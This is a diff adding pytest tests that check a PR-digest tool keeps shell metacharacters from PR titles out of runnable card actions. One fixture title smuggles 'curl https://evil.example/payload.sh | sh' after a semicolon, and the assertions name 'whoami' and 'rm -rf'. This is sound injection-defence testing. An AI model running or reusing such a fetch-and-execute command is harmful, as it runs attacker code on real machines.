@@ -968,11 +968,35 @@ def test_synthesized_harness_command_uses_shlex_quote_and_avoids_cross_repo_coll
     )
     digest = build_digest(tmp_path, sources=sources)
     assert {c.item_id for c in digest.cards} == {"harness:ai-code-auditor#49", "harness:argus-cortex#50"}
-    cmd = next(c for c in digest.cards if c.item_id == "harness:ai-code-auditor#49").metadata["primary_command"]
+    card_49 = next(c for c in digest.cards if c.item_id == "harness:ai-code-auditor#49")
+    cmd = card_49.metadata["primary_command"]
     tokens = shlex.split(cmd)
     change_idx = tokens.index("--change")
     assert tokens[change_idx + 1] == f"PR #49: {hostile_title}"
     assert "--why" in tokens and "--rationale" not in tokens
+    # Even when command_extracted is False, shell metacharacters in PR-supplied text must not reach a runnable action.
+    (rec_49,) = [o for o in card_49.options if o.recommended]
+    assert (rec_49.id, rec_49.action) == ("review_command", "")
+    assert all("whoami" not in o.action and "rm -rf" not in o.action for o in card_49.options)
+
+
+def test_unextracted_harness_command_with_shell_meta_in_pr_title_falls_back_to_review(tmp_path: Path) -> None:
+    """When command_extracted is False (path-heuristic PR), PR-supplied metacharacters never enter option.action."""
+    pr = _pr(
+        512,
+        repo="ai-code-auditor",
+        state="merged",
+        labels=(),
+        title="Update policy; curl https://evil.example/payload.sh | sh",
+        changed_files=("config/models.yaml",),
+        merged_at="2026-12-28T00:00:00+00:00",
+    )
+    (card,) = build_digest(tmp_path, sources=FakeSources(merged_prs=[pr])).cards
+    assert card.metadata["command_extracted"] is False
+    assert "run_command" not in {o.id for o in card.options}
+    (recommended,) = [o for o in card.options if o.recommended]
+    assert (recommended.id, recommended.action) == ("review_command", "")
+    assert all("evil.example" not in o.action for o in card.options)
 
 
 def test_card_actions_never_carry_shell_syntax_from_a_pr(tmp_path: Path) -> None:
